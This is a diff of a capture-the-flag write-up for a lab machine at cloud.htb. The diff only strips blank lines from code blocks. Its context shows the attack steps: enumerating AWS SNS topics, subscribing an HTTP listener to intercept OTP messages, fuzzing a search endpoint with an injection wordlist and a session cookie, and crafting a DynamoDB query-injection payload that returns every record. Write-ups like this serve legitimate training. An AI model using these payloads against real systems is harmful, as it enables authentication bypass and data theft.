@@ -95,7 +95,6 @@ You can think of the topics like queues in RabbitMQ or topics in Kafka if you're
 So first, we want to see what SNS topics are available:
 
 ```bash
-
 aws sns list-topics --endpoint-url http://cloud.htb
 ```
 
@@ -110,7 +109,6 @@ At first, I wanted to try running a lambda function when an OTP was generated. H
 A good way to just read the content of the message would be using the 'http' protocol (protocols is how AWS calls the notification methods) for receiving the notification. Subscribing using 'http' as the protocol makes SNS send your server a POST request every time a new message appears on the topic that you're subscribed to.  
 
 ```bash
-
 aws sns subscribe \
     --topic-arn arn:aws:sns:us-east-2:000000000000:otp \
     --protocol http \
@@ -148,7 +146,6 @@ After trying many different inputs I couldn't get any kind of output from that e
 
 So, I decided to try fuzzing that endpoint using wfuzz
 ```bash
-
 wfuzz \
     -z file,/usr/share/wordlists/wfuzz/Injections/All_attack.txt \
     -d "q=FUZZ" -b session=eyJhdXRoIjp0cnVlLCJsb2dnZWRpbiI6dHJ1ZX0.YtPMqA.KBX2_5stpWbkhc0RW72Ead7H89Y \
@@ -175,7 +172,6 @@ Because we can already see how the payload looks because of the error message, w
 The current payload looks like this 
 
 ```bash
-
 {"servername":{"ComparisonOperator": "EQ", "AttributeValueList":[{"S":"<user_input>"}]}}  
 ```
 
@@ -185,7 +181,6 @@ We can try to add another condition that will select all the entries from that d
 
 We want the new payload to be something like:
 ```bash
-
 {
     "servername": {
         "ComparisonOperator": "EQ",
@@ -209,7 +204,6 @@ We want the new payload to be something like:
 That would be mean that the value of the parameter for the search endpoint looks like this:  
 
 ```bash
-
 q=test"}]}, "servername": {"ComparisonOperator": "GT", "AttributeValueList":[{"S": " }
 ```
 
